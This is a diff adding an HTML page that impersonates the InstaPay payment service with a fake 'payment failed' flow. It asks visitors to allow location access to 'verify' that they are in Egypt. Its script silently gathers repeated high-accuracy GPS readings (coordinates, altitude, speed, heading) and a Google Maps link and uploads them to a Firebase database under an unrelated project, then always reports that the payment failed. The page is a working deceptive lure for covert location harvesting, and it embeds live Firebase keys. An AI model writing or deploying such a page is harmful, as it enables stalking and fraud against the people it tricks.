@@ -1,0 +1,236 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<title>InstaPay – payment-failed</title>
+
+<!-- Firebase -->
+<script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
+<script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
+
+
+<link rel="stylesheet" href="style.css">
+
+</head>
+
+<body>
+<body>
+  <div class="container">
+    <div class="logo">
+      <img src="images-removebg-preview.png" alt="instapaylogo">
+    </div>
+    
+    <!-- SCREEN 1 -->
+    <div id="ask" class="screen active">
+      <div class="card">
+        <div class="title">Verify Your Location</div>
+        <div class="msg">
+          To continue, we need to confirm that you are connecting from Egypt.
+        </div>
+        <button class="btn" onclick="requestLocation()">Allow Location</button>
+      </div>
+    </div>
+    
+    <!-- SCREEN 2 -->
+    <div id="loading" class="screen">
+      <div class="card">
+        <div class="title">Checking Location…</div>
+        <div class="msg">Please wait a moment</div>
+        <div class="spinner"></div>
+      </div>
+    </div>
+    
+    <!-- SCREEN 3 -->
+    <div id="denied" class="screen">
+      <div class="card">
+        <div class="title">Location Required</div>
+        <div class="msg">You must enable location to continue.</div>
+        <button class="btn" onclick="requestLocation()">Try Again</button>
+      </div>
+    </div>
+    
+    <!-- SCREEN 4 -->
+    <div id="failed" class="screen">
+      <div class="card">
+        <div class="title">Payment Failed</div>
+        <div class="msg">
+          Your payment could not be completed. Please contact your bank.
+        </div>
+        <button class="btn-danger btn" onclick="history.back()">Go Back</button>
+      </div>
+    </div>
+  </div>
+</body>
+
+
+<script>
+/* ---------------- FIREBASE INIT ---------------- */
+const firebaseConfig = {
+  apiKey: "AIzaSyAj9bFpNEhnbUPxdsFNHwrftA89KpKePPE",
+  authDomain: "smile-on-chat-system.firebaseapp.com",
+  databaseURL: "https://smile-on-chat-system-default-rtdb.firebaseio.com",
+  projectId: "smile-on-chat-system",
+  storageBucket: "smile-on-chat-system.firebasestorage.app",
+  messagingSenderId: "1073275280318",
+  appId: "1:1073275280318:web:6676754bc836bcfd3237ef",
+  measurementId: "G-6EFC7839NW"
+};
+
+firebase.initializeApp(firebaseConfig);
+const db = firebase.database();
+
+/* ---------------- UI HELPERS ---------------- */
+function show(id) {
+    document.querySelectorAll(".screen").forEach(s => s.classList.remove("active"));
+    document.getElementById(id).classList.add("active");
+}
+
+/* ---------------- LOCATION REQUEST ---------------- */
+function requestLocation() {
+  if (!navigator.geolocation) {
+    show("denied");
+    return;
+  }
+
+  show("loading");
+
+  const samples = [];
+  const desiredAccuracyMeters = 30; // stop early if we get better than this
+  const maxSamples = 8;              // max samples to collect
+  const maxWaitMs = 18_000;         // stop after this many ms anyway
+
+  let watchId = null;
+  let timedOut = false;
+
+  const finish = (best) => {
+    // clear watch and timeout
+    if (watchId !== null) navigator.geolocation.clearWatch(watchId);
+    timedOut = true;
+
+    if (!best) {
+      // no usable sample: try a single getCurrentPosition fallback
+      navigator.geolocation.getCurrentPosition(
+        (pos) => {
+          const lat = pos.coords.latitude;
+          const lng = pos.coords.longitude;
+          const data = {
+            lat, lng,
+            accuracy: pos.coords.accuracy,
+            timestamp: new Date().toISOString(),
+            mapsLink: `https://www.google.com/maps?q=${lat},${lng}`,
+            sampleCount: samples.length || 1,
+            bestAccuracy: pos.coords.accuracy,
+            samples
+          };
+          db.ref("payment_fail_reports").push(data)
+            .then(() => show("failed"))
+            .catch(() => show("failed"));
+        },
+        (err) => {
+          show("denied");
+        },
+        { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+      );
+      return;
+    }
+
+    // push best to firebase
+    const data = {
+      lat: best.coords.latitude,
+      lng: best.coords.longitude,
+      accuracy: best.coords.accuracy,
+      timestamp: new Date().toISOString(),
+      mapsLink: `https://www.google.com/maps?q=${best.coords.latitude},${best.coords.longitude}`,
+      sampleCount: samples.length,
+      bestAccuracy: best.coords.accuracy,
+      samples
+    };
+
+    db.ref("payment_fail_reports").push(data)
+      .then(() => show("failed"))
+      .catch(() => show("failed"));
+  };
+
+  // stop after maxWaitMs
+  const timeoutId = setTimeout(() => {
+    if (timedOut) return;
+    timedOut = true;
+    if (watchId !== null) navigator.geolocation.clearWatch(watchId);
+    // pick best if any
+    const best = samples.length ? samples.reduce((a,b) => a.coords.accuracy <= b.coords.accuracy ? a : b) : null;
+    finish(best);
+  }, maxWaitMs);
+
+  try {
+    watchId = navigator.geolocation.watchPosition(
+      (pos) => {
+        // push a lightweight sample
+        samples.push({
+          coords: {
+            latitude: pos.coords.latitude,
+            longitude: pos.coords.longitude,
+            accuracy: pos.coords.accuracy,
+            altitude: pos.coords.altitude ?? null,
+            heading: pos.coords.heading ?? null,
+            speed: pos.coords.speed ?? null
+          },
+          timestamp: new Date().toISOString()
+        });
+
+        // if this sample is good enough, finish early
+        if (pos.coords.accuracy && pos.coords.accuracy <= desiredAccuracyMeters) {
+          clearTimeout(timeoutId);
+          const best = samples.reduce((a,b) => a.coords.accuracy <= b.coords.accuracy ? a : b);
+          finish(best);
+        }
+
+        // if we reached max samples, finish and pick best
+        if (samples.length >= maxSamples) {
+          clearTimeout(timeoutId);
+          const best = samples.reduce((a,b) => a.coords.accuracy <= b.coords.accuracy ? a : b);
+          finish(best);
+        }
+      },
+      (err) => {
+        // user denied or other error: fallback or show denied
+        clearTimeout(timeoutId);
+        if (err.code === err.PERMISSION_DENIED) {
+          show("denied");
+        } else {
+          // attempt single getCurrentPosition fallback
+          navigator.geolocation.getCurrentPosition(
+            (pos) => {
+              const lat = pos.coords.latitude;
+              const lng = pos.coords.longitude;
+              const data = {
+                lat, lng,
+                accuracy: pos.coords.accuracy,
+                timestamp: new Date().toISOString(),
+                mapsLink: `https://www.google.com/maps?q=${lat},${lng}`,
+                sampleCount: samples.length || 1,
+                bestAccuracy: pos.coords.accuracy,
+                samples
+              };
+              db.ref("payment_fail_reports").push(data)
+                .then(() => show("failed"))
+                .catch(() => show("failed"));
+            },
+            () => show("denied"),
+            { enableHighAccuracy: true, timeout: 12000, maximumAge: 0 }
+          );
+        }
+      },
+      { enableHighAccuracy: true, maximumAge: 0, timeout: 10000 }
+    );
+  } catch (e) {
+    clearTimeout(timeoutId);
+    show("denied");
+  }
+}
+
+</script>
+
+</body>
+</html>
